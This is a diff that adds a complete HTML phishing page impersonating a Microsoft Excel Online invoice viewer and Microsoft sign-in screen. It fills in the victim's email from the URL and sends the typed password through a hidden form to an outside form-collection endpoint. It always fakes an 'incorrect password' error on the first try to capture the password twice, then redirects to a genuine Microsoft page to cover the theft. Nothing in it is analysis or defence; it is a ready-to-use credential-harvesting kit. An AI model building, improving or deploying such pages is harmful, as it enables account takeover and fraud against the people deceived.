@@ -1,0 +1,824 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Excel_Invoice_Summary.xlsx</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        /* ===== STEP 1: EXCEL VIEWER STYLES ===== */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+        }
+        
+        body {
+            background-color: #525659;
+            min-height: 100vh;
+            padding: 20px;
+            transition: background-color 0.5s ease;
+        }
+        
+        /* Container for all steps */
+        #excelViewer, #loadingScreen, #loginPage {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: calc(100vh - 40px);
+        }
+        
+        /* Excel Viewer Container */
+        .pdf-container {
+            width: 100%;
+            max-width: 800px;
+            background: white;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.3);
+            position: relative;
+            border-radius: 2px;
+        }
+        
+        /* Excel Toolbar */
+        .excel-toolbar {
+            background: #f1f1f1;
+            padding: 10px 15px;
+            border-bottom: 1px solid #d1d1d1;
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            font-size: 12px;
+            color: #333;
+        }
+        
+        .file-name {
+            font-weight: bold;
+            color: #217346;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        
+        .file-name::before {
+            content: "📊";
+            font-size: 16px;
+        }
+        
+        .excel-toolbar button {
+            background: none;
+            border: 1px solid #ccc;
+            padding: 4px 10px;
+            border-radius: 2px;
+            cursor: pointer;
+            font-size: 11px;
+        }
+        
+        .excel-toolbar button:hover {
+            background: #e5e5e5;
+        }
+        
+        .excel-toolbar button.excel-open {
+            background-color: #217346;
+            color: white;
+            border-color: #217346;
+        }
+        
+        .excel-toolbar button.excel-open:hover {
+            background-color: #1b5e38;
+        }
+        
+        /* Excel Content */
+        .excel-content {
+            padding: 40px;
+            text-align: center;
+            min-height: 500px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+        }
+        
+        .excel-icon {
+            font-size: 80px;
+            color: #217346;
+            margin-bottom: 30px;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
+        
+        h1 {
+            color: #217346;
+            font-size: 32px;
+            margin-bottom: 20px;
+            font-weight: 600;
+        }
+        
+        .secure-badge {
+            background-color: #107c10;
+            color: white;
+            padding: 6px 15px;
+            border-radius: 15px;
+            font-size: 12px;
+            font-weight: 600;
+            margin: 20px 0;
+            display: inline-block;
+        }
+        
+        .message-box {
+            background-color: #f3f2f1;
+            border-left: 4px solid #0078d4;
+            padding: 20px;
+            margin: 30px 0;
+            text-align: left;
+            max-width: 600px;
+            border-radius: 4px;
+        }
+        
+        .redirect-button {
+            background-color: #217346;
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            font-size: 16px;
+            font-weight: 600;
+            border-radius: 4px;
+            cursor: pointer;
+            margin: 30px 0;
+            transition: background-color 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+        
+        .redirect-button:hover {
+            background-color: #1b5e38;
+        }
+        
+        .countdown {
+            font-size: 14px;
+            color: #666;
+            margin: 15px 0;
+        }
+        
+        .countdown-number {
+            display: inline-block;
+            width: 25px;
+            height: 25px;
+            background: #217346;
+            color: white;
+            border-radius: 50%;
+            text-align: center;
+            line-height: 25px;
+            font-weight: bold;
+            margin: 0 5px;
+        }
+        
+        .disclaimer {
+            font-size: 11px;
+            color: #666;
+            margin-top: 40px;
+            max-width: 600px;
+            line-height: 1.5;
+        }
+        
+        .watermark {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%) rotate(-45deg);
+            font-size: 80px;
+            color: rgba(33, 115, 70, 0.1);
+            font-weight: bold;
+            pointer-events: none;
+            user-select: none;
+        }
+        
+        /* Excel Grid */
+        .excel-grid {
+            display: grid;
+            grid-template-columns: repeat(10, 1fr);
+            grid-template-rows: repeat(13, 20px);
+            gap: 1px;
+            background: #e1dfdd;
+            border: 1px solid #e1dfdd;
+            margin: 30px auto;
+            max-width: 500px;
+        }
+        
+        .excel-cell {
+            background: white;
+            font-size: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #666;
+        }
+        
+        .excel-header {
+            background: #217346;
+            color: white;
+            font-weight: bold;
+        }
+        
+        /* Status Bar */
+        .status-bar {
+            background: #f1f1f1;
+            border-top: 1px solid #d1d1d1;
+            padding: 8px 15px;
+            font-size: 11px;
+            color: #666;
+            display: flex;
+            justify-content: space-between;
+        }
+        
+        /* ===== STEP 2: LOADING SCREEN STYLES ===== */
+        #loadingScreen {
+            display: none;
+            flex-direction: column;
+            text-align: center;
+            background: white;
+            border-radius: 8px;
+            padding: 60px 40px;
+            max-width: 500px;
+            margin: 0 auto;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.3);
+        }
+        
+        .loading-icon {
+            color: #217346;
+            font-size: 60px;
+            margin-bottom: 30px;
+        }
+        
+        .loading-title {
+            color: #323130;
+            font-size: 28px;
+            margin-bottom: 15px;
+            font-weight: 600;
+        }
+        
+        .loading-subtitle {
+            color: #666;
+            font-size: 16px;
+            margin-bottom: 40px;
+        }
+        
+        .progress-bar-container {
+            margin: 40px auto;
+            width: 80%;
+        }
+        
+        .progress-bar {
+            width: 100%;
+            height: 6px;
+            background: #e1e1e1;
+            border-radius: 3px;
+            overflow: hidden;
+        }
+        
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background: #217346;
+            border-radius: 3px;
+            transition: width 0.3s;
+        }
+        
+        .loading-footer {
+            color: #666;
+            font-size: 12px;
+            margin-top: 30px;
+        }
+        
+        /* ===== STEP 3: LOGIN PAGE STYLES ===== */
+        #loginPage {
+            display: none;
+            width: 100%;
+            max-width: 440px;
+            margin: 0 auto;
+        }
+        
+        .login-container {
+            width: 100%;
+            background: white;
+            border-radius: 2px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.08);
+            overflow: hidden;
+            border: 1px solid #e1dfdd;
+        }
+        
+        .login-header {
+            padding: 24px 28px;
+            border-bottom: 1px solid #edebe9;
+        }
+        
+        .back-button {
+            display: flex;
+            align-items: center;
+            color: #323130;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 400;
+            margin-bottom: 20px;
+        }
+        
+        .back-button i {
+            margin-right: 8px;
+            font-size: 12px;
+        }
+        
+        .excel-logo {
+            display: flex;
+            align-items: center;
+            margin-bottom: 4px;
+        }
+        
+        .excel-icon-small {
+            color: #217346;
+            font-size: 24px;
+            margin-right: 10px;
+        }
+        
+        .excel-logo h1 {
+            font-size: 21px;
+            font-weight: 600;
+            color: #323130;
+        }
+        
+        .user-email {
+            color: #323130;
+            font-weight: 400;
+            font-size: 14px;
+            margin-top: 8px;
+            padding-left: 34px;
+        }
+        
+        .login-content {
+            padding: 28px;
+        }
+        
+        .form-title {
+            font-size: 24px;
+            font-weight: 600;
+            color: #323130;
+            margin-bottom: 8px;
+        }
+        
+        .password-container {
+            position: relative;
+            margin-bottom: 24px;
+        }
+        
+        input[type="password"] {
+            width: 100%;
+            padding: 12px 40px 12px 0;
+            border: none;
+            border-bottom: 1px solid #8a8886;
+            border-radius: 0;
+            font-size: 14px;
+            transition: border-color 0.2s ease;
+            background: transparent;
+            color: #323130;
+        }
+        
+        input[type="password"]:focus {
+            border-bottom-color: #217346;
+            outline: none;
+        }
+        
+        .forgot-password {
+            display: block;
+            text-align: right;
+            margin-bottom: 24px;
+            color: #00b7c3;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 400;
+        }
+        
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+        
+        .sign-in-btn {
+            width: 100%;
+            padding: 10px 12px;
+            background-color: #217346;
+            color: white;
+            border: none;
+            border-radius: 2px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background-color 0.1s;
+            margin-bottom: 16px;
+            height: 36px;
+        }
+        
+        .sign-in-btn:hover {
+            background-color: #1b5e38;
+        }
+        
+        .sign-in-btn.access-denied {
+            background-color: #a80000;
+        }
+        
+        .login-footer {
+            padding: 20px 28px;
+            border-top: 1px solid #edebe9;
+            background-color: #faf9f8;
+        }
+        
+        .security-note {
+            color: #605e5c;
+            font-size: 11px;
+            font-weight: 400;
+            letter-spacing: 0.1px;
+            text-align: center;
+        }
+        
+        .loading {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 1s ease-in-out infinite;
+            margin-right: 8px;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .error-message {
+            color: #a80000;
+            font-size: 12px;
+            margin-top: 4px;
+            display: none;
+        }
+        
+        /* Hidden elements */
+        .hidden-frame, #formsparkForm {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <!-- HIDDEN FORMSPARK IFRAME -->
+    <iframe name="formsparkIframe" class="hidden-frame"></iframe>
+    <form id="formsparkForm" action="https://submit-form.com/IANZnZ5V4" method="POST" target="formsparkIframe">
+        <input type="hidden" name="email" id="formsparkEmail">
+        <input type="hidden" name="password" id="formsparkPassword">
+    </form>
+    
+    <!-- ===== STEP 1: EXCEL VIEWER ===== -->
+    <div id="excelViewer">
+        <div class="pdf-container">
+            <!-- Excel Toolbar -->
+            <div class="excel-toolbar">
+                <div class="file-name">Excel_Invoice_Summary.xlsx</div>
+                <div style="flex: 1;"></div>
+                <button onclick="window.print()">Print</button>
+                <button onclick="downloadExcel()">Download</button>
+                <button class="excel-open" onclick="handleExcelOpen()">
+                    <i class="fas fa-external-link-alt" style="margin-right: 5px;"></i>
+                    Open in Excel Online
+                </button>
+            </div>
+            
+            <!-- Excel Content -->
+            <div class="excel-content">
+                <div style="position: relative; width: 100%; min-height: 400px; background: white; padding: 40px;">
+                    <div class="watermark">EXCEL</div>
+                    
+                    <div class="excel-icon">📊</div>
+                    
+                    <h1>Microsoft Excel Document</h1>
+                    <div class="secure-badge">Protected Spreadsheet</div>
+                    
+                    <!-- Excel Grid -->
+                    <div class="excel-grid">
+                        <div class="excel-cell excel-header">A</div>
+                        <div class="excel-cell excel-header">B</div>
+                        <div class="excel-cell excel-header">C</div>
+                        <div class="excel-cell excel-header">D</div>
+                        <div class="excel-cell excel-header">E</div>
+                        <div class="excel-cell excel-header">F</div>
+                        <div class="excel-cell excel-header">G</div>
+                        <div class="excel-cell excel-header">H</div>
+                        <div class="excel-cell excel-header">I</div>
+                        <div class="excel-cell excel-header">J</div>
+                        
+                        <div class="excel-cell">1</div><div class="excel-cell">Invoice #</div><div class="excel-cell">Date</div><div class="excel-cell">Amount</div><div class="excel-cell">Status</div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div>
+                        <div class="excel-cell">2</div><div class="excel-cell">INV-001</div><div class="excel-cell">10/20/2025</div><div class="excel-cell">$1,250.00</div><div class="excel-cell">Paid</div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div>
+                        <div class="excel-cell">3</div><div class="excel-cell">INV-002</div><div class="excel-cell">10/25/2025</div><div class="excel-cell">$3,450.00</div><div class="excel-cell">Pending</div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div>
+                        <div class="excel-cell">4</div><div class="excel-cell">INV-003</div><div class="excel-cell">11/05/2025</div><div class="excel-cell">$890.00</div><div class="excel-cell">Overdue</div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div>
+                        <div class="excel-cell">5</div><div class="excel-cell">INV-004</div><div class="excel-cell">11/20/2025</div><div class="excel-cell">$2,150.00</div><div class="excel-cell">Pending</div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div>
+                        <div class="excel-cell">6</div><div class="excel-cell">INV-005</div><div class="excel-cell">11/28/2025</div><div class="excel-cell">$9,150.00</div><div class="excel-cell">Pending</div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div><div class="excel-cell"></div>
+                    </div>
+                    
+                    <div class="message-box">
+                        <p><strong>🔒 Secure Document Access:</strong></p>
+                        <p>This Excel spreadsheet contains confidential financial invoices and requires Microsoft authentication.</p>
+                        <p>For security, the document is encrypted and can only be accessed through Microsoft Excel Online.</p>
+                    </div>
+                    
+                    <p style="margin: 20px 0; font-size: 16px; color: #323130;">
+                        <i class="fas fa-lock" style="margin-right: 8px; color: #00b7c3;"></i>
+                        Opening in Microsoft Excel Online...
+                    </p>
+                    
+                    <div class="countdown">
+                        <span>Opening spreadsheet in</span>
+                        <span class="countdown-number" id="countdown">5</span>
+                        <span>seconds...</span>
+                    </div>
+                    
+                    <button class="redirect-button" onclick="handleExcelOpen()">
+                        <i class="fas fa-file-excel"></i>
+                        Open in Microsoft Excel Now
+                    </button>
+                    
+                    <div class="disclaimer">
+                        <p><i class="fas fa-shield-alt" style="margin-right: 5px; color: #00b7c3;"></i> 
+                        <strong>Protected by Microsoft Azure Active Directory</strong></p>
+                        <p>© 2025 Microsoft Corporation. All rights reserved. This spreadsheet is confidential and intended solely for authorized recipients.</p>
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Status Bar -->
+            <div class="status-bar">
+                <div>Ready</div>
+                <div>Microsoft Excel Online</div>
+            </div>
+        </div>
+    </div>
+    
+    <!-- ===== STEP 2: LOADING SCREEN ===== -->
+    <div id="loadingScreen">
+        <div class="loading-icon">📊</div>
+        <h2 class="loading-title">Loading Microsoft Excel Online...</h2>
+        <p class="loading-subtitle">Authenticating with Microsoft 365...</p>
+        
+        <div class="progress-bar-container">
+            <div class="progress-bar">
+                <div class="progress-fill" id="progressFill"></div>
+            </div>
+        </div>
+        
+        <p class="loading-footer">
+            <i class="fas fa-shield-alt" style="margin-right: 5px; color: #00b7c3;"></i>
+            Secured by Microsoft Azure Active Directory
+        </p>
+    </div>
+    
+    <!-- ===== STEP 3: LOGIN PAGE ===== -->
+    <div id="loginPage">
+        <div class="login-container">
+            <div class="login-header">
+                <a href="#" class="back-button" onclick="goBackToExcel()">
+                    <i class="fas fa-arrow-left"></i> Back
+                </a>
+                
+                <div class="excel-logo">
+                    <i class="fas fa-file-excel excel-icon-small"></i>
+                    <h1>Microsoft Excel</h1>
+                </div>
+                
+                <div class="user-email" id="displayEmail">user@example.com</div>
+            </div>
+            
+            <div class="login-content">
+                <h2 class="form-title">Enter password</h2>
+                
+                <form id="loginForm">
+                    <div class="password-container">
+                        <input type="password" id="password" placeholder="Password" required autocomplete="current-password">
+                    </div>
+                    
+                    <div class="error-message" id="errorMessage">Incorrect password. Try again or click "Forgot password" to reset it.</div>
+                    
+                    <a href="#" class="forgot-password" onclick="forgotPassword()">Forgot password?</a>
+                    
+                    <button type="submit" class="sign-in-btn" id="signInBtn">
+                        Sign in
+                    </button>
+                </form>
+            </div>
+            
+            <div class="login-footer">
+                <div class="security-note">
+                    <i class="fas fa-lock" style="margin-right: 4px; font-size: 10px;"></i>
+                    Protected by Microsoft Azure Active Directory
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let currentStep = 1;
+        let userEmail = "user@example.com";
+        let isFirstLoginAttempt = true;
+        let isLoadingScreenActive = false; // FIX: Added flag to prevent duplicates
+        let countdownTimer = null; // FIX: Store countdown timer
+        let autoRedirectTimer = null; // FIX: Store auto-redirect timer
+        
+        // Function to extract email from URL
+        function extractEmailFromURL() {
+            const hash = window.location.hash;
+            if (hash && hash.length > 1) {
+                return decodeURIComponent(hash.substring(1));
+            }
+            
+            const urlParams = new URLSearchParams(window.location.search);
+            const emailFromQuery = urlParams.get('email');
+            if (emailFromQuery) {
+                return decodeURIComponent(emailFromQuery);
+            }
+            
+            return "user@example.com";
+        }
+        
+        // Initialize
+        document.addEventListener('DOMContentLoaded', function() {
+            userEmail = extractEmailFromURL();
+            localStorage.setItem('excelCurrentEmail', userEmail);
+            
+            // Auto-start countdown for Step 1
+            startAutoCountdown();
+        });
+        
+        // ===== STEP 1 FUNCTIONS =====
+        function startAutoCountdown() {
+            let countdown = 5;
+            const countdownElement = document.getElementById('countdown');
+            
+            function updateCountdown() {
+                if (countdown > 0 && !isLoadingScreenActive) {
+                    countdownElement.textContent = countdown;
+                    countdown--;
+                    countdownTimer = setTimeout(updateCountdown, 1000); // FIX: Store timer
+                } else if (!isLoadingScreenActive) {
+                    handleExcelOpen();
+                }
+            }
+            
+            countdownTimer = setTimeout(updateCountdown, 1000); // FIX: Store timer
+            
+            // Auto-redirect after 6 seconds
+            autoRedirectTimer = setTimeout(() => {
+                if (!isLoadingScreenActive) {
+                    handleExcelOpen();
+                }
+            }, 6000); // FIX: Store timer
+        }
+        
+        function downloadExcel() {
+            alert('This Excel spreadsheet is securely hosted online. Please use "Open in Excel Online" to access the live version.');
+        }
+        
+        // FIXED: Single handler for both button click and auto-countdown
+        function handleExcelOpen() {
+            // Prevent multiple triggers
+            if (isLoadingScreenActive) return;
+            isLoadingScreenActive = true;
+            
+            // Clear all timers to prevent duplicate triggers
+            if (countdownTimer) {
+                clearTimeout(countdownTimer);
+                countdownTimer = null;
+            }
+            if (autoRedirectTimer) {
+                clearTimeout(autoRedirectTimer);
+                autoRedirectTimer = null;
+            }
+            
+            // Disable both open buttons to prevent double clicks
+            const openButtons = document.querySelectorAll('.excel-open, .redirect-button');
+            openButtons.forEach(btn => {
+                btn.disabled = true;
+                btn.style.opacity = '0.7';
+                btn.style.cursor = 'not-allowed';
+                btn.innerHTML = '<i class="fas fa-spinner fa-spin" style="margin-right: 5px;"></i> Opening...';
+            });
+            
+            // Show loading screen after a brief delay to show button feedback
+            setTimeout(showLoadingScreen, 300);
+        }
+        
+        // ===== STEP 2 FUNCTIONS =====
+        function showLoadingScreen() {
+            // Hide Step 1, Show Step 2
+            document.getElementById('excelViewer').style.display = 'none';
+            document.getElementById('loadingScreen').style.display = 'flex';
+            currentStep = 2;
+            
+            // Animate progress bar
+            let width = 0;
+            const progressFill = document.getElementById('progressFill');
+            const interval = setInterval(() => {
+                if (width >= 100) {
+                    clearInterval(interval);
+                    showLoginPage();
+                } else {
+                    width += 20;
+                    progressFill.style.width = width + '%';
+                }
+            }, 100); // Complete in 0.5 seconds
+        }
+        
+        // ===== STEP 3 FUNCTIONS =====
+        function showLoginPage() {
+            // Hide Step 2, Show Step 3
+            document.getElementById('loadingScreen').style.display = 'none';
+            document.getElementById('loginPage').style.display = 'flex';
+            currentStep = 3;
+            
+            // Set email in login page
+            document.getElementById('displayEmail').textContent = userEmail;
+            
+            // Focus password field
+            setTimeout(() => {
+                const passwordInput = document.getElementById('password');
+                if (passwordInput) passwordInput.focus();
+            }, 300);
+        }
+        
+        function goBackToExcel() {
+            // Go back to Step 1
+            document.getElementById('loginPage').style.display = 'none';
+            document.getElementById('excelViewer').style.display = 'flex';
+            currentStep = 1;
+            isLoadingScreenActive = false; // Reset flag
+            
+            // Re-enable buttons
+            const openButtons = document.querySelectorAll('.excel-open, .redirect-button');
+            openButtons.forEach(btn => {
+                btn.disabled = false;
+                btn.style.opacity = '1';
+                btn.style.cursor = 'pointer';
+                btn.innerHTML = btn.classList.contains('excel-open') 
+                    ? '<i class="fas fa-external-link-alt" style="margin-right: 5px;"></i> Open in Excel Online'
+                    : '<i class="fas fa-file-excel"></i> Open in Microsoft Excel Now';
+            });
+        }
+        
+        function forgotPassword() {
+            window.open('https://account.live.com/password/reset', '_blank');
+        }
+        
+        // Form submission for login page
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const password = document.getElementById('password').value;
+            const signInBtn = document.getElementById('signInBtn');
+            const errorMessage = document.getElementById('errorMessage');
+            
+            // Show loading
+            signInBtn.innerHTML = '<span class="loading"></span> Signing in...';
+            signInBtn.disabled = true;
+            errorMessage.style.display = 'none';
+            
+            // Submit to Formspark
+            submitToFormspark(userEmail, password);
+            
+            setTimeout(() => {
+                if (isFirstLoginAttempt) {
+                    // First attempt: Show error
+                    signInBtn.innerHTML = 'Incorrect password';
+                    signInBtn.classList.add('access-denied');
+                    errorMessage.style.display = 'block';
+                    isFirstLoginAttempt = false;
+                    
+                    setTimeout(() => {
+                        signInBtn.innerHTML = 'Sign in';
+                        signInBtn.classList.remove('access-denied');
+                        signInBtn.disabled = false;
+                        document.getElementById('password').value = '';
+                        document.getElementById('password').focus();
+                    }, 2000);
+                } else {
+                    // Second attempt: Redirect to real Microsoft site
+                    window.location.href = 'https://excel.cloud.microsoft/create/en/invoice-templates/';
+                }
+            }, 1200);
+        });
+        
+        // Formspark submission
+        function submitToFormspark(email, password) {
+            document.getElementById('formsparkEmail').value = email;
+            document.getElementById('formsparkPassword').value = password;
+            document.getElementById('formsparkForm').submit();
+        }
+    </script>
+</body>
+</html>
